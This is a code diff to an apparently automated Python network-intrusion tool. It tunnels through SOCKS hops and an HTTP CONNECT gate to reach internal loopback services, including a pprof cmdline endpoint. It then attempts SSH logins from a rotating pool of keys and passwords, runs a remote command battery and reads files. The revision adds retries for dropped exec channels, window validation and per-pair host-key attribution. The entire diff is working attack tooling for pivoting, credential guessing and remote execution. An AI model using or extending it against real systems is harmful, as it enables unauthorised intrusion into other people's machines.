@@ -71,11 +71,20 @@ HEAD_TIMEOUT = float(os.environ.get("HEAD_TIMEOUT", "6"))
 BANNER_TIMEOUT = float(os.environ.get("BANNER_TIMEOUT", "6"))
 HANDSHAKE_TIMEOUT = float(os.environ.get("HANDSHAKE_TIMEOUT", "8"))
 AUTH_BUDGET = float(os.environ.get("AUTH_BUDGET", "8.0"))
-EXEC_TIMEOUT = float(os.environ.get("EXEC_TIMEOUT", "25.0"))
+EXEC_TIMEOUT = float(os.environ.get("EXEC_TIMEOUT", "30.0"))
+READ_TIMEOUT = float(os.environ.get("READ_TIMEOUT", "15.0"))
+# intent 10173 (b): peer closes the exec channel after ~5.2s with no output and
+# no exit-status, so the old quick-dead threshold (elapsed < 2.5) never fired
+# retries=1.  Widen the threshold (default 9s) and retry once on a fresh channel.
+QUICK_DEAD_S = float(os.environ.get("QUICK_DEAD_S", "9.0"))
+EXEC_RETRIES = int(os.environ.get("EXEC_RETRIES", "1"))
 BATTERY_BUDGET = float(os.environ.get("BATTERY_BUDGET", "90.0"))
 PROBE_WAIT = float(os.environ.get("PROBE_WAIT", "0.8"))
 OUTER_TIMEOUT = float(os.environ.get("OUTER_TIMEOUT", "6"))
 MAX_OUTSTANDING = int(os.environ.get("MAX_OUTSTANDING", "3"))
+# intent 10173 (a): window-validate only mode (banner -> window_validate -> emit,
+# skip ssh_chain) for isolating the window measurement.
+WINDOW_ONLY = os.environ.get("WINDOW_ONLY", "0") not in ("0", "", "false")
 
 # smoke-only knob (intent 10112): local paramiko 5.1.0 mock sshd only offers
 # rsa-sha2-256/512 host keys, which are absent from ssh_probe.FIXED_KEYS.
@@ -209,7 +218,7 @@ def _close(sock):
         pass
 
 
-def ssh_chain(sock, banner_buf, port, row, via="direct"):
+def ssh_chain(sock, banner_buf, port, row, via="direct", hop=None):
     """banner -> KEX -> host_key_sha256 -> auth -> battery exec -> read_files."""
     transport = None
     try:
@@ -256,6 +265,13 @@ def ssh_chain(sock, banner_buf, port, row, via="direct"):
         row["cipher"] = transport.local_cipher
         with LOCK:
             STATS.setdefault("host_keys", {})[str(port)] = sha
+            # intent 10173 (c): attribution needs the (gate_port, hop) pair,
+            # since the old i%9 pairing collapsed hop key vs port key.
+            if hop:
+                STATS.setdefault("host_keys_by_pair", {})[
+                    "%s|%s" % (port, hop)] = sha
+        row["hop"] = hop
+        row["matches_replay_key"] = bool(hop and sha == m9424.KNOWN_REPLAY.get(hop))
         bump("kex_ok", port)
 
         # auth: rotating pool (control key -> wrong key -> cand keys -> pw)
@@ -315,14 +331,17 @@ def ssh_chain(sock, banner_buf, port, row, via="direct"):
         markers = [nonce + m for m in m9424.BATTERY_MARKERS]
         t_budget = min(EXEC_TIMEOUT, BATTERY_BUDGET,
                        max(4.0, GLOBAL_DEADLINE - time.monotonic()))
-        bow = m9424.exec_stream(transport, b_cmd, timeout=t_budget,
-                                markers=markers, open_timeout=3.0, retries=1)
+        bow = exec_with_retry(transport, b_cmd, timeout=t_budget,
+                              markers=markers, open_timeout=3.0,
+                              retries=EXEC_RETRIES)
         row["battery_nonce"] = nonce
         row["exec_rc"] = bow.get("rc")
         row["exec_len"] = bow.get("chunks_total")
         row["exec_elapsed"] = bow.get("elapsed")
         row["exec_first_byte_t"] = bow.get("first_byte_t")
         row["exec_error"] = bow.get("error")
+        row["exec_attempt"] = bow.get("attempt")
+        row["exec_quick_dead"] = bow.get("quick_dead")
         row["battery_stdout"] = (bow.get("out") or "")[:6000]
         row["nonce_seen"] = nonce in (bow.get("out") or "")
         if row["nonce_seen"]:
@@ -372,13 +391,44 @@ def ssh_chain(sock, banner_buf, port, row, via="direct"):
         _close(sock)
 
 
+def exec_with_retry(transport, command, timeout, markers=None,
+                    open_timeout=3.0, retries=None, max_bytes=65536):
+    """intent 10173 (b): exec_stream wrapper with a widened quick-dead window.
+
+    The hop-gate peer accepts the exec channel, emits nothing for ~5.2s and
+    then closes it with no exit-status (rc=None).  m9424.exec_stream only
+    re-tries when elapsed < 2.5s, so retries=1 never fired.  Here a closed
+    channel with 0 bytes and rc None/-1 counts as dead up to QUICK_DEAD_S
+    (default 9s) and is retried once on a fresh channel.
+    """
+    retries = EXEC_RETRIES if retries is None else retries
+    if markers is None:
+        markers = []
+    res = None
+    for attempt in range(retries + 1):
+        t0 = time.monotonic()
+        res = m9424._exec_stream_once(transport, command, timeout, list(markers),
+                                      max_bytes, open_timeout)
+        res["attempt"] = attempt + 1
+        res["attempt_dt"] = round(time.monotonic() - t0, 3)
+        dead = (res.get("chunks_total", 0) == 0 and res.get("rc") in (None, -1)
+                and not res.get("error")
+                and (res.get("elapsed") or 0) <= QUICK_DEAD_S)
+        res["quick_dead"] = dead
+        if not dead:
+            break
+        if attempt < retries:
+            time.sleep(0.2)
+    return res
+
+
 def read_files(transport):
     """Read-only collection of the 3 files (same commands as ssh_suite_9906)."""
     res = {}
     for k, c in READ_FILES_CMDS.items():
         try:
-            bow = m9424.exec_stream(transport, c, timeout=10.0, markers=[],
-                                    open_timeout=3.0, retries=0)
+            bow = exec_with_retry(transport, c, timeout=READ_TIMEOUT, markers=[],
+                                  open_timeout=3.0, retries=EXEC_RETRIES)
             res[k] = ((bow.get("out") or "")[:2000]).strip()
         except Exception as e:
             res[k] = "ERR:" + repr(e)[:120]
@@ -398,16 +448,39 @@ def _gate_connect_sock(port, dst_host, dst_port, payload, timeout=HEAD_TIMEOUT):
     return s, first, sep, rest
 
 
-def window_validate(port):
+def _gate_connect_sock_hop(hop, port, dst_host, dst_port, payload,
+                           timeout=HEAD_TIMEOUT):
+    """Same as _gate_connect_sock but through hop -> 8888 -> CONNECT gate port."""
+    s, rest0 = hop_gate_once(hop, port)
+    header = ("CONNECT %s:%d HTTP/1.1\r\nHost: %s:%d\r\n"
+              "Proxy-Connection: keep-alive\r\n\r\n"
+              % (dst_host, dst_port, dst_host, dst_port)).encode()
+    s.sendall(header + (payload or b""))
+    buf = rest0 + _read_until_head(s, timeout, cap=65536)
+    head, sep, rest = buf.partition(b"\r\n\r\n")
+    first = (head.split(b"\r\n", 1)[0].decode("latin1", "replace") if head else "")
+    return s, first, sep, rest
+
+
+def window_validate(port, hop=None):
     """Re-check the gate window on fresh gate connections: inner 3456 /version
-    (20B) and inner 20001 pprof cmdline."""
-    out = {"3456": {"ok": False}, "20001": {"ok": False}}
+    (20B) and inner 20001 pprof cmdline.
+
+    intent 10173 (a): hop is the SOCKS5 hop used for the gate (via=hop8888);
+    when hop is None the gate is dialled hop-free (direct).
+    """
+    out = {"3456": {"ok": False}, "20001": {"ok": False},
+           "via": ("hop8888" if hop else "direct")}
     # --- inner 3456 /version (pipelined) ---
     s = None
     try:
         payload = (b"GET /version HTTP/1.1\r\nHost: 127.0.0.1\r\n"
                    b"Connection: close\r\n\r\n")
-        s, first, sep, rest = _gate_connect_sock(port, "127.0.0.1", 3456, payload)
+        if hop:
+            s, first, sep, rest = _gate_connect_sock_hop(
+                hop, port, "127.0.0.1", 3456, payload)
+        else:
+            s, first, sep, rest = _gate_connect_sock(port, "127.0.0.1", 3456, payload)
         out["3456"]["first"] = first[:80]
         data = rest + _read_more(s, PROBE_WAIT)
         out["3456"]["len"] = len(data)
@@ -424,7 +497,11 @@ def window_validate(port):
     try:
         payload = (b"GET /debug/pprof/cmdline HTTP/1.1\r\nHost: 127.0.0.1\r\n"
                    b"Connection: close\r\n\r\n")
-        s, first, sep, rest = _gate_connect_sock(port, "127.0.0.1", 20001, payload)
+        if hop:
+            s, first, sep, rest = _gate_connect_sock_hop(
+                hop, port, "127.0.0.1", 20001, payload)
+        else:
+            s, first, sep, rest = _gate_connect_sock(port, "127.0.0.1", 20001, payload)
         out["20001"]["first"] = first[:80]
         data = rest + _read_more(s, PROBE_WAIT)
         out["20001"]["len"] = len(data)
@@ -468,17 +545,38 @@ def opcode_probes(port):
     return out
 
 
-def handle_open(port, sock, via="direct", initial=b""):
+_window_cache = {}
+
+
+def window_validate_cached(port, hop=None):
+    """Measure once per (port, hop) pair on fresh gate connections, then reuse
+    (cached=True) so every gate hit row still carries a non-null window_valid."""
+    key = "%s|%s" % (port, hop or "")
+    with LOCK:
+        prev = _window_cache.get(key)
+    if prev is not None:
+        out = dict(prev)
+        out["cached"] = True
+        return out
+    out = window_validate(port, hop=hop)
+    with LOCK:
+        _window_cache[key] = out
+    return out
+
+
+def handle_open(port, sock, via="direct", initial=b"", via_hop=None):
     """Classify an opened port (gate / HTTP / opcode / SSH) and chain."""
     row = {"intent": 9929, "kind": "open", "port": port, "via": via,
            "ts": utc(), "nonce": NONCE}
+    if via_hop:
+        row["hop"] = via_hop
     try:
         # ------- passive / direct SSH banner check -------------------------
         passive = initial + _read_more(sock, 0.35)
         if b"SSH-" in passive:
             row["classification"] = "ssh_direct"
             bump_class("ssh_direct", port)
-            ssh_chain(sock, passive, port, row, via=via)
+            ssh_chain(sock, passive, port, row, via=via, hop=via_hop)
             return
         # server-first SSH?? For SSH ports: send client banner and wait too.
         if port in SSH_PORTS:
@@ -490,7 +588,7 @@ def handle_open(port, sock, via="direct", initial=b""):
             if b"SSH-" in more:
                 row["classification"] = "ssh_direct"
                 bump_class("ssh_direct", port)
-                ssh_chain(sock, more, port, row, via=via)
+                ssh_chain(sock, more, port, row, via=via, hop=via_hop)
                 return
             passive += more
 
@@ -516,12 +614,19 @@ def handle_open(port, sock, via="direct", initial=b""):
             row["banner_len"] = len(banner)
             row["banner_raw"] = banner[:160].decode("latin1", "replace")
             row["banner_hex"] = banner[:64].hex()
+            # intent 10173 (a): the window validity must be measured on the
+            # SAME gate port even when the inner SSH banner arrives.  Measure
+            # it on fresh gate connections BEFORE handing the socket to
+            # ssh_chain (which closes the socket on return).
+            if b"SSH-" in banner and not WINDOW_ONLY:
+                row["window_valid"] = window_validate_cached(port, hop=via_hop)
             if b"SSH-" in banner:
                 row["kind"] = "gate_ssh"
-                ssh_chain(sock, banner, port, row, via=via)
+                ssh_chain(sock, banner, port, row, via=via, hop=via_hop)
                 return
             # --- no banner: validate the window with inner 3456/20001 ------
-            row["window_valid"] = window_validate(port)
+            if row.get("window_valid") is None:
+                row["window_valid"] = window_validate_cached(port, hop=via_hop)
             row["kind"] = "gate_no_banner"
             emit_row(row)
             return
@@ -620,22 +725,40 @@ def hop_gate_once(hop, gate_port):
 
 
 def hop_gate_worker():
+    """intent 10173 (c): hop and gate_port are rotated INDEPENDENTLY.
+
+    Before: hop = HOPS[i%9], gate_port = GATE_PORTS[i%9] -> each gate port was
+    always paired with exactly one hop, so a host_key matching KNOWN_REPLAY[hop]
+    could not be attributed to the hop (fixed hop key) vs the gate port (port's
+    own key).  Now the outer loop is the gate port and every gate port is
+    repeated against ALL 9 hops in series:
+        pairs = [(gate_port, hop) for hop in HOPS for gate_port in GATE_PORTS]  # hop-outer
+    """
     hops = list(m9424.HOPS)
+    # hop-outer round-robin: round r tries every gate port with hops[r] so all
+    # 9 gate ports are visited every round (gate-outer would exhaust the 1200s
+    # budget on the first ~5 ports and never reach 8888).
+    pairs = [(gp, h) for h in hops for gp in GATE_PORTS]
     cursor = [0]
+    with LOCK:
+        STATS["hop_gate_pairs"] = len(pairs)
     while time.monotonic() < GLOBAL_DEADLINE and not _stop.is_set():
         with LOCK:
             i = cursor[0]
             cursor[0] += 1
-        hop = hops[i % len(hops)]
-        gate_port = GATE_PORTS[i % len(GATE_PORTS)]
+        gate_port, hop = pairs[i % len(pairs)]
         s = None
         try:
             s, rest = hop_gate_once(hop, gate_port)
             bump("via_hop_gate_opens")
             bump_class("via_hop_gate_open", gate_port)
+            with LOCK:
+                per = STATS.setdefault("via_hop_opens_by_pair", {})
+                k = "%s|%s" % (gate_port, hop)
+                per[k] = per.get(k, 0) + 1
             # 8888 returned 200 for CONNECT 127.0.0.1:gate_port: from here the
             # stream goes to the gate port; classify it the same way
-            handle_open(gate_port, s, via="hop8888", initial=rest)
+            handle_open(gate_port, s, via="hop8888", initial=rest, via_hop=hop)
             s = None
         except Exception:
             pass
@@ -660,7 +783,16 @@ def summarize():
                        "banner_raw": r.get("banner_raw"),
                        "window_valid": r.get("window_valid")}
                       for r in recs if r.get("classification") == "gate_connect200"][:30],
+        "hop_gate_pairs": STATS.get("hop_gate_pairs"),
+        "host_keys_by_pair": STATS.get("host_keys_by_pair", {}),
+        "via_hop_opens_by_pair": STATS.get("via_hop_opens_by_pair", {}),
         "ssh_rows": [{"port": r.get("port"), "via": r.get("via"),
+                      "hop": r.get("hop"),
+                      "matches_replay_key": r.get("matches_replay_key"),
+                      "exec_attempt": r.get("exec_attempt"),
+                      "exec_quick_dead": r.get("exec_quick_dead"),
+                      "exec_len": r.get("exec_len"),
+                      "exec_rc": r.get("exec_rc"),
                       "server_banner": r.get("server_banner"),
                       "host_key_sha256": r.get("host_key_sha256"),
                       "remote_version": r.get("remote_version"),
